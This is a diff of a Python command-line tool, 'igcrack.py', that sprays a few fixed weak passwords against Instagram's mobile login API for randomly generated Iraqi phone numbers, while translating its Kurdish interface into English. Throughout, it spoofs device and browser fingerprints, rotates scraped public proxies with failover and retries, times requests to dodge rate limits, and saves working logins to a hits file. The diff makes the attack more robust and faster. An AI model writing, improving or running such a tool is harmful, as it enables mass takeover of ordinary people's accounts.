@@ -1,10 +1,10 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-igcrack.py — CLI ی پشکنینی ئەکاونتی ئینستاگرام (ژمارە عێراقییەکان)
+igcrack.py — Instagram account checker for Iraqi numbers (CLI)
 
     pip install requests
-    pip install curl_cffi      # زۆر پێشنیار دەکرێت
+    pip install curl_cffi      # strongly recommended
     python igcrack.py
 """
 
@@ -34,7 +34,7 @@ if os.name == "nt":
     os.system("")
 
 
-# ═══════════════════════ ڕەنگەکان ═══════════════════════
+# ═══════════════════════ colors ═══════════════════════
 class C:
     R = "\033[0m"; B = "\033[1m"; D = "\033[2m"
     CY = "\033[96m"; MG = "\033[95m"; GR = "\033[92m"
@@ -45,7 +45,7 @@ def clr(t, c):
     return f"{c}{t}{C.R}"
 
 
-# ═══════════════════════ سەبەتە ═══════════════════════
+# ═══════════════════════ constants ═══════════════════════
 API = "https://i.instagram.com/api/v1"
 APP_ID = "567067343352427"
 ASBD_ID = "129477"
@@ -54,9 +54,8 @@ APP_VERSIONS = ["269.0.0.18.75", "275.0.0.27.98", "282.0.0.19.114"]
 
 STATIC_PASSWORDS = ["1122334455", "1234512345", "1234554321"]
 
-# پێشگرەکانی مۆبایلی عێراق (075x Asiacell، 077x/078x Korek، 079x Zain ...)
-PREFIXES = ["750", "751", "752", "770", "771", "772", "780", "781",
-            "782", "790", "791", "792", "730", "731", "740", "741", "760", "761"]
+# Iraqi mobile prefixes: 0750/0751 Asiacell, 0770/0771 Korek, 0780/0781 Korek
+PREFIXES = ["750", "751", "770", "771", "780", "781"]
 
 DEVICE_POOL = [
     {"manufacturer": "samsung", "model": "SM-A525F", "device": "a52q", "cpu": "qcom",
@@ -74,12 +73,14 @@ DEVICE_POOL = [
 ]
 
 PROXY_SOURCES = [
-    "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=http&timeout=10000&country=all&ssl=all&anonymity=all",
+    "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=http&timeout=5000&country=all&ssl=all&anonymity=all",
     "https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/http.txt",
     "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/http.txt",
     "https://raw.githubusercontent.com/clarketm/proxy-list/master/proxy-list-raw.txt",
     "https://proxy-list.download/api/v1/get?type=http",
     "https://raw.githubusercontent.com/proxifly/free-proxy-list/main/proxies/protocols/http/data.txt",
+    "https://raw.githubusercontent.com/vakhov/fresh-proxy-list/master/http.txt",
+    "https://raw.githubusercontent.com/zloi-user/hideip.me/main/http.txt",
 ]
 
 SEED_PROXIES = [
@@ -87,8 +88,10 @@ SEED_PROXIES = [
     "8.219.97.248:80", "103.149.162.194:80", "194.233.69.89:443",
 ]
 
+FAIL_LIMIT = 3          # consecutive failures before a proxy is dropped
 
-# ═══════════════════════ فینگەرپرینت ═══════════════════════
+
+# ═══════════════════════ fingerprint ═══════════════════════
 class Identity:
     def __init__(self):
         self.device_id = str(uuid.uuid4())
@@ -145,13 +148,16 @@ def payload(phone, pw, i, csrf, n):
     }
 
 
-# ═══════════════════════ ڕێکخەری پرۆکسی ═══════════════════════
+# ═══════════════════════ proxy manager ═══════════════════════
 class ProxyManager:
     def __init__(self):
         self.lock = threading.Lock()
-        self.proxies = []
+        self.alive = []
+        self.dead = set()
+        self.fails = {}
         self.idx = 0
         self.enabled = True
+        self.validated = False
 
     def load_file(self, path="proxies.txt"):
         p = Path(path)
@@ -160,7 +166,7 @@ class ProxyManager:
         got = [l.strip() for l in p.read_text().splitlines()
                if re.fullmatch(r"\d{1,3}(?:\.\d{1,3}){3}:\d{2,5}", l.strip())]
         with self.lock:
-            self.proxies = list(dict.fromkeys(self.proxies + got))
+            self.alive = list(dict.fromkeys(self.alive + got))
         return len(got)
 
     def fetch(self, on_msg=print):
@@ -175,20 +181,21 @@ class ProxyManager:
             except Exception:
                 pass
         with self.lock:
-            self.proxies = list(dict.fromkeys(self.proxies + sorted(found)))
-        on_msg(clr(f"  ✔ {len(self.proxies)} پرۆکسی بارکرا", C.GR))
-        return len(self.proxies)
+            self.alive = list(dict.fromkeys(self.alive + sorted(found)))
+        self.validated = False
+        on_msg(clr(f"  + {len(self.alive)} proxies loaded", C.GR))
+        return len(self.alive)
 
-    def validate(self, workers=60, on_msg=print):
+    def validate(self, workers=100, on_msg=print):
         with self.lock:
-            pool = list(self.proxies)
+            pool = list(self.alive)
         if not pool:
             return 0
-        alive = []
+        ok = []
 
         def chk(px):
             try:
-                r = http.get("https://i.instagram.com/api/v1/", timeout=8,
+                r = http.get("https://i.instagram.com/api/v1/", timeout=6,
                              proxies={"http": f"http://{px}", "https": f"http://{px}"})
                 if r.status_code < 500:
                     return px
@@ -196,32 +203,53 @@ class ProxyManager:
                 pass
             return None
 
-        on_msg(clr(f"  ⏳ تاقیکردنەوەی {len(pool)} پرۆکسی...", C.YL))
+        on_msg(clr(f"  testing {len(pool)} proxies ...", C.YL))
         with ThreadPoolExecutor(max_workers=workers) as ex:
             for res in ex.map(chk, pool):
                 if res:
-                    alive.append(res)
+                    ok.append(res)
         with self.lock:
-            self.proxies = alive
-        on_msg(clr(f"  ✔ {len(alive)} پرۆکسی زیندوو", C.GR))
-        return len(alive)
+            self.alive = ok
+            self.dead.clear()
+            self.fails.clear()
+            self.validated = True
+        on_msg(clr(f"  + {len(ok)} alive / {len(pool) - len(ok)} dropped", C.GR))
+        return len(ok)
 
     def next(self):
         if not self.enabled:
             return None
         with self.lock:
-            if not self.proxies:
+            n = len(self.alive)
+            if not n:
                 return None
-            p = self.proxies[self.idx % len(self.proxies)]
-            self.idx += 1
-            return p
+            for _ in range(n):
+                p = self.alive[self.idx % n]
+                self.idx += 1
+                if p not in self.dead:
+                    return p
+            return None
+
+    def report_ok(self, p):
+        if not p:
+            return
+        with self.lock:
+            self.fails[p] = 0
+
+    def report_fail(self, p):
+        if not p:
+            return
+        with self.lock:
+            self.fails[p] = self.fails.get(p, 0) + 1
+            if self.fails[p] >= FAIL_LIMIT:
+                self.dead.add(p)
 
     def count(self):
         with self.lock:
-            return len(self.proxies)
+            return len(self.alive) - len(self.dead)
 
 
-# ═══════════════════════ لۆگین ═══════════════════════
+# ═══════════════════════ login ═══════════════════════
 def attempt(phone, pw, n, proxy):
     i = Identity()
     s = http.Session(impersonate="chrome") if _IMPERSONATE else http.Session()
@@ -229,14 +257,14 @@ def attempt(phone, pw, n, proxy):
         s.proxies = {"http": f"http://{proxy}", "https": f"http://{proxy}"}
     try:
         s.headers.update({"User-Agent": i.ua()})
-        r0 = s.get("https://www.instagram.com/", timeout=30)
+        r0 = s.get("https://www.instagram.com/", timeout=25)
         csrf = s.cookies.get("csrftoken")
         if not csrf:
             m = re.search(r'"csrf_token":"([^"]+)"', r0.text or "")
             csrf = m.group(1) if m else secrets.token_hex(16)
-        time.sleep(random.uniform(1.2, 3.5))
+        time.sleep(random.uniform(1.0, 3.0))
         r = s.post(f"{API}/accounts/login/", data=payload(phone, pw, i, csrf, n),
-                   headers=headers(i, csrf), timeout=40)
+                   headers=headers(i, csrf), timeout=35)
         try:
             d = r.json()
         except Exception:
@@ -259,12 +287,13 @@ def attempt(phone, pw, n, proxy):
             return "BLOCKED", "", None
         return "ERROR", f"{r.status_code} {err or msg[:80]}", None
     except Exception as e:
-        return "ERROR", type(e).__name__, None
+        # network level failure -> proxy is probably dead
+        return "NETERR", type(e).__name__, None
     finally:
         s.close()
 
 
-# ═══════════════════════ سەرۆک ═══════════════════════
+# ═══════════════════════ banner ═══════════════════════
 LOGO = r"""
  ██╗ ██████╗     ██████╗██╗     ██╗
  ██║██╔════╝    ██╔════╝██║     ██║
@@ -279,22 +308,24 @@ def banner():
     os.system("cls" if os.name == "nt" else "clear")
     for line in LOGO.strip("\n").split("\n"):
         print(clr(line, C.MG))
-    print(clr("      ── INSTAGRAM IRAQI CHECKER ──", C.CY))
-    print(clr("        پشکنەری ئەکاونتی ئینستاگرام v2.0", C.D))
-    print(clr("  " + "─" * 52, C.D))
+    print(clr("      -- INSTAGRAM IRAQI CHECKER --", C.CY))
+    print(clr("           mobile API  |  v3.0", C.D))
+    print(clr("  " + "-" * 52, C.D))
 
 
-# ═══════════════════════ دۆخ ═══════════════════════
+# ═══════════════════════ state ═══════════════════════
 class Stats:
     def __init__(self):
         self.lock = threading.Lock()
         self.done = 0
+        self.net = 0
         self.hits = []
-        self.start = time.time()
 
-    def bump(self):
+    def bump(self, net=False):
         with self.lock:
             self.done += 1
+            if net:
+                self.net += 1
 
     def hit(self, phone, pw, user):
         with self.lock:
@@ -302,14 +333,14 @@ class Stats:
 
 
 CFG = {
-    "count": 50,
+    "count": 100,
     "threads": 4,
-    "delay": 45,
-    "jitter": 45,
-    "gap": 120,
+    "delay": 30,
+    "jitter": 30,
+    "gap": 60,
     "max_attempts": 4,
+    "retries": 3,
     "prefixes": PREFIXES,
-    "loop": False,
 }
 
 PM = ProxyManager()
@@ -342,19 +373,33 @@ def worker(q):
             phone, pws = q.get_nowait()
         except Empty:
             return
+
         for n, pw in enumerate(pws, 1):
-            proxy = PM.next()
-            status, extra, cookies = attempt(phone, pw, n, proxy)
+            status, extra = "NETERR", "no proxy"
+            for _ in range(CFG["retries"] + 1):
+                proxy = PM.next()
+                status, extra, _c = attempt(phone, pw, n, proxy)
+                if status != "NETERR":
+                    PM.report_ok(proxy)
+                    break
+                PM.report_fail(proxy)
+
+            if status == "NETERR":
+                STATS.bump(net=True)
+                print(f"  {clr('NETFAIL'.ljust(9), C.RD)} {phone}  {clr(pw, C.WH)}  "
+                      f"no working proxy")
+                continue
+
             tag = {"HIT": C.GR, "2FA": C.CY, "CHALLENGE": C.YL,
                    "FAIL": C.D, "WAIT": C.BL, "BLOCKED": C.RD, "ERROR": C.RD}[status]
-            print(f"  {clr(status.ljust(9), tag)} {phone}  {clr(pw, C.WH)}  "
-                  f"{clr((proxy or 'direct')[:22], C.D)}  {extra[:40]}")
+            print(f"  {clr(status.ljust(9), tag)} {phone}  {clr(pw, C.WH)}  {extra[:40]}")
             write_row([phone, pw, status, extra])
             STATS.bump()
 
             if status == "HIT":
                 STATS.hit(phone, pw, extra)
-                Path("hits.txt").open("a").write(f"{phone}:{pw} -> @{extra}\n")
+                with Path("hits.txt").open("a") as f:
+                    f.write(f"{phone}:{pw} -> @{extra}\n")
                 break
             if status in ("2FA", "CHALLENGE", "BLOCKED"):
                 break
@@ -362,7 +407,7 @@ def worker(q):
                 time.sleep(420)
             elif n < len(pws):
                 time.sleep(CFG["delay"] + random.uniform(0, CFG["jitter"]))
-        time.sleep(random.uniform(0, CFG["gap"] / max(CFG["threads"], 1)))
+
         q.task_done()
 
 
@@ -377,10 +422,13 @@ def run_batch(numbers=None, total=None):
         for _ in range(total):
             q.put(gen_job())
 
+    if PM.count() and not PM.validated:
+        PM.validate()
     if not PM.count():
-        print(clr("  ⚠ هیچ پرۆکسی نییە — بە IP ی خۆت دەکەم", C.YL))
+        print(clr("  ! no proxies - running on your own IP", C.YL))
 
-    print(clr(f"\n  ▶ {total} ئەکاونت | {CFG['threads']} thread | {PM.count()} پرۆکسی\n", C.CY))
+    print(clr(f"\n  > {total} accounts | {CFG['threads']} threads | "
+              f"{PM.count()} proxies\n", C.CY))
     threads = [threading.Thread(target=worker, args=(q,), daemon=True)
                for _ in range(CFG["threads"])]
     for t in threads:
@@ -390,17 +438,18 @@ def run_batch(numbers=None, total=None):
             while t.is_alive():
                 t.join(1)
     except KeyboardInterrupt:
-        print(clr("\n  ⏹ وەستێنرا.", C.YL))
+        print(clr("\n  stopped.", C.YL))
 
-    print(clr(f"\n  ✔ تەواو — {STATS.done} هەوڵ | {len(STATS.hits)} HIT", C.GR))
+    print(clr(f"\n  done - {STATS.done} attempts | {len(STATS.hits)} hits"
+              f" | {STATS.net} network fails", C.GR))
     if STATS.hits:
-        print(clr("\n  ── سەرکەوتوو ──", C.GR))
+        print(clr("\n  -- HITS --", C.GR))
         for ph, pw, u in STATS.hits:
             print(f"  {ph}:{pw}  @{u}")
     print()
 
 
-# ═══════════════════════ مێنیو ═══════════════════════
+# ═══════════════════════ menus ═══════════════════════
 def ask(msg, default):
     v = input(clr(f"  {msg} [{default}]: ", C.CY)).strip()
     return int(v) if v.isdigit() else default
@@ -409,43 +458,47 @@ def ask(msg, default):
 def menu_settings():
     while True:
         banner()
-        print(clr("  ── ڕێکخستن ──", C.YL))
-        print(f"  1) ژمارەی ئەکاونت     : {clr(CFG['count'], C.WH)}")
-        print(f"  2) thread             : {clr(CFG['threads'], C.WH)}")
-        print(f"  3) delay (چرکە)       : {clr(CFG['delay'], C.WH)}")
-        print(f"  4) jitter             : {clr(CFG['jitter'], C.WH)}")
-        print(f"  5) هەوڵ بۆ هەر ئەکاونت  : {clr(CFG['max_attempts'], C.WH)}")
-        print(f"  6) پێشگرەکان          : {clr(len(CFG['prefixes']), C.WH)} دانە")
-        print(f"  7) گەڕانەوە")
-        c = input(clr("  › ", C.MG)).strip()
-        if c == "1": CFG["count"] = ask("ژمارە", CFG["count"])
-        elif c == "2": CFG["threads"] = max(1, ask("thread", CFG["threads"]))
+        print(clr("  -- SETTINGS --", C.YL))
+        print(f"  1) accounts to generate : {clr(CFG['count'], C.WH)}")
+        print(f"  2) threads              : {clr(CFG['threads'], C.WH)}")
+        print(f"  3) delay (sec)          : {clr(CFG['delay'], C.WH)}")
+        print(f"  4) jitter               : {clr(CFG['jitter'], C.WH)}")
+        print(f"  5) attempts per account : {clr(CFG['max_attempts'], C.WH)}")
+        print(f"  6) proxy retries        : {clr(CFG['retries'], C.WH)}")
+        print(f"  7) prefixes             : {clr(','.join(CFG['prefixes']), C.WH)}")
+        print("  8) back")
+        c = input(clr("  > ", C.MG)).strip()
+        if c == "1": CFG["count"] = ask("count", CFG["count"])
+        elif c == "2": CFG["threads"] = max(1, ask("threads", CFG["threads"]))
         elif c == "3": CFG["delay"] = ask("delay", CFG["delay"])
         elif c == "4": CFG["jitter"] = ask("jitter", CFG["jitter"])
-        elif c == "5": CFG["max_attempts"] = min(4, max(1, ask("هەوڵ", CFG["max_attempts"])))
-        elif c == "6":
-            s = input(clr("  پێشگر بە کۆما (750,770,...): ", C.CY)).strip()
+        elif c == "5": CFG["max_attempts"] = min(4, max(1, ask("attempts", CFG["max_attempts"])))
+        elif c == "6": CFG["retries"] = max(0, ask("retries", CFG["retries"]))
+        elif c == "7":
+            s = input(clr("  prefixes (comma separated): ", C.CY)).strip()
             if s: CFG["prefixes"] = [x.strip().lstrip("0") for x in s.split(",") if x.strip()]
-        elif c == "7": return
+        elif c == "8": return
 
 
 def menu_proxy():
     while True:
         banner()
-        print(clr("  ── پرۆکسی ──", C.YL))
-        print(f"  بارکراو: {clr(PM.count(), C.WH)} | چالاک: {clr(PM.enabled, C.WH)}")
-        print("  1) هێنانی خۆکاری لیستی گشتی")
-        print("  2) بارکردن لە proxies.txt")
-        print("  3) تاقیکردنەوە و فلتەرکردن")
-        print("  4) چالاک/ناچالاک")
-        print("  5) پاککردنەوە")
-        print("  6) گەڕانەوە")
-        c = input(clr("  › ", C.MG)).strip()
+        print(clr("  -- PROXIES --", C.YL))
+        print(f"  loaded: {clr(PM.count(), C.WH)} | enabled: {clr(PM.enabled, C.WH)} | "
+              f"validated: {clr(PM.validated, C.WH)}")
+        print("  1) fetch public list")
+        print("  2) load proxies.txt")
+        print("  3) test & filter")
+        print("  4) enable / disable")
+        print("  5) clear all")
+        print("  6) back")
+        c = input(clr("  > ", C.MG)).strip()
         if c == "1": PM.fetch()
-        elif c == "2": print(clr(f"  {PM.load_file()} بارکرا", C.GR))
+        elif c == "2": print(clr(f"  {PM.load_file()} loaded", C.GR))
         elif c == "3": PM.validate()
         elif c == "4": PM.enabled = not PM.enabled
-        elif c == "5": PM.proxies = []
+        elif c == "5":
+            PM.alive = []; PM.dead.clear(); PM.validated = False
         elif c == "6": return
         time.sleep(0.6)
 
@@ -453,36 +506,36 @@ def menu_proxy():
 def menu():
     while True:
         banner()
-        print(f"  پرۆکسی: {clr(PM.count(), C.WH)}   thread: {clr(CFG['threads'], C.WH)}\n")
-        print("  1) " + clr("دەستپێکردن بە ژمارەی خۆکار", C.GR))
-        print("  2) لە فایلەوە (phones.txt)")
-        print("  3) بە دەست بنووسە")
-        print("  4) ڕێکخستن")
-        print("  5) پرۆکسی")
-        print("  0) دەرچوون")
-        c = input(clr("\n  › ", C.MG)).strip()
+        print(f"  proxies: {clr(PM.count(), C.WH)}   threads: {clr(CFG['threads'], C.WH)}\n")
+        print("  1) " + clr("start with generated numbers", C.GR))
+        print("  2) load from file (phones.txt)")
+        print("  3) paste numbers")
+        print("  4) settings")
+        print("  5) proxies")
+        print("  0) exit")
+        c = input(clr("\n  > ", C.MG)).strip()
 
         if c == "1":
-            n = ask("چەند ئەکاونت", CFG["count"])
+            n = ask("how many accounts", CFG["count"])
             if not PM.count():
                 PM.load_file()
             run_batch(total=n)
-            input(clr("  Enter بۆ گەڕانەوە...", C.D))
+            input(clr("  Enter to go back...", C.D))
         elif c == "2":
-            p = Path(input(clr("  ناوی فایل: ", C.CY)).strip() or "phones.txt")
+            p = Path(input(clr("  file name: ", C.CY)).strip() or "phones.txt")
             if not p.exists():
-                print(clr("  فایل نەدۆزرایەوە", C.RD)); time.sleep(1.5); continue
+                print(clr("  file not found", C.RD)); time.sleep(1.5); continue
             nums = []
             for l in p.read_text().splitlines():
                 d = re.sub(r"\D", "", l)
                 if d.startswith("964") and len(d) == 13:
                     nums.append("+" + d)
             if not nums:
-                print(clr("  هیچ ژمارەیەکی دروست نییە", C.RD)); time.sleep(1.5); continue
+                print(clr("  no valid numbers", C.RD)); time.sleep(1.5); continue
             run_batch(numbers=nums)
-            input(clr("  Enter بۆ گەڕانەوە...", C.D))
+            input(clr("  Enter to go back...", C.D))
         elif c == "3":
-            print(clr("  ژمارەکان (بە بۆشایی/دێڕ جیایان بکەرەوە، Enter بۆ تەواو):", C.CY))
+            print(clr("  numbers (space/newline separated, empty line to finish):", C.CY))
             raw = []
             while True:
                 l = input("  ")
@@ -497,24 +550,24 @@ def menu():
                         nums.append("+" + d)
             if nums:
                 run_batch(numbers=nums)
-            input(clr("  Enter بۆ گەڕانەوە...", C.D))
+            input(clr("  Enter to go back...", C.D))
         elif c == "4":
             menu_settings()
         elif c == "5":
             menu_proxy()
         elif c == "0":
             banner()
-            print(clr("  بەخێربێیت دیسان.\n", C.MG))
+            print(clr("  bye.\n", C.MG))
             return
 
 
 if __name__ == "__main__":
-    print(clr(f"  HTTP: {'curl_cffi' if _IMPERSONATE else 'requests'}", C.D))
+    print(clr(f"  HTTP layer: {'curl_cffi' if _IMPERSONATE else 'requests'}", C.D))
     if not _IMPERSONATE:
-        print(clr("  ⚠ curl_cffi دابمەزرێنە بۆ بلۆکی کەمتر: pip install curl_cffi", C.YL))
+        print(clr("  ! install curl_cffi for fewer blocks: pip install curl_cffi", C.YL))
     time.sleep(1)
     PM.load_file()
     try:
         menu()
     except KeyboardInterrupt:
-        print(clr("\n  دەرچوو.", C.MG))
+        print(clr("\n  exited.", C.MG))
